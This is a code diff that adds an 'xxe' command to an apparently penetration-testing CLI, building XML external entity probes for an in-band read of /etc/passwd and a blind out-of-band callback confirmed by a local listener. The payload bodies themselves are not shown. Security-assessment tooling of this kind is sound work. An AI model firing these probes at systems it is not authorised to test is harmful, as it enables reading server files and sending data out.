@@ -772,6 +772,49 @@ def oob_listen(
         lis.stop()
 
 
+@app.command("xxe")
+def xxe(
+    file: str = typer.Option("file:///etc/passwd", "--file", help="file URI for the in-band read payload"),
+    oob: bool = typer.Option(False, "--oob", help="also run a listener and print+await a blind OOB payload"),
+    host: str = typer.Option("127.0.0.1", "--host", help="OOB listener interface"),
+    port: int = typer.Option(0, "--port", help="OOB listener port (0 = ephemeral)"),
+    wait: float = typer.Option(10.0, "--wait", help="seconds to wait for an OOB callback"),
+    external_dtd: bool = typer.Option(False, "--external-dtd", help="use the external-DTD stage-1 form"),
+) -> None:
+    """Generate XXE probe payloads (in-band file read + optional blind OOB).
+
+    Prints the XML to drop into an XML/SOAP request body. These are *probes* to
+    send through OPTIC under the sender's guardrails — this command only builds
+    them (and, with --oob, stands up a listener to confirm a blind callback).
+    The entity-expansion / billion-laughs DoS family is excluded by policy.
+    """
+    from .exploit import xxe as _xxe
+
+    inband = _xxe.xxe_file_read(file)
+    console.print("[green]in-band XXE[/green] (evaluator: xxe_file)")
+    console.print(f"  Content-Type: {inband.content_type}")
+    console.print(f"  look for: {inband.what_to_look_for}")
+    console.print(inband.body + "\n")
+
+    if not oob:
+        return
+
+    from .oob import OOBListener
+
+    with OOBListener(host=host, port=port) as lis:
+        payload = _xxe.oob_probe(lis, external_dtd=external_dtd)
+        console.print(f"[green]blind OOB XXE[/green] listener http://{lis.host}:{lis.port}")
+        console.print(f"  token: [bold]{payload.token}[/bold]")
+        console.print(f"  look for: {payload.what_to_look_for}")
+        console.print(payload.body + "\n")
+        console.print(f"[dim]waiting up to {wait:g}s for a callback…[/dim]")
+        verdict = _xxe.confirm_oob(lis, payload.token, timeout=wait)
+        if verdict.confirmed:
+            console.print(f"[bold red]CONFIRMED[/bold red] {verdict.signal}")
+        else:
+            console.print(f"[yellow]no callback[/yellow] — {verdict.signal}")
+
+
 @app.command("jwt")
 def jwt_audit_cmd(
     token: str = typer.Argument(..., help="A JWT, or a file/blob that contains one or more."),
